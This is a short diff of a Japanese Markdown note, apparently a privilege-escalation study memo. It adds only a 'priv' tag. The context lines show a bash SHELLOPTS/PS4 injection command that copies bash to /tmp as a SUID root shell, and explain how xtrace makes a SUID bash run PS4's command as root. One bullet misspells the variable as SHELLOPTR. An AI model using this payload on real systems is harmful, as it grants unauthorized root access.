@@ -109,3 +109,7 @@ env -i SHELLOPTS=xtrace PS4='$(cp /bin/bash /tmp/rootbash; chmod +xs /tmp/rootba
 - `SHELLOPTR=xtrace` で、bash起動時に、`set -x` (trace)を強制的に有効
 - `PS4=$()` で、xtraceにより各コマンド実行直前に任意のコマンドが評価・実行
 - つまり、SUID 実行されるbashが起動直後からxtraceを有効にした状態でPS4を評価し、root権限で `$()` 内のコマンドが実行される。
+
+## Tag
+
+priv
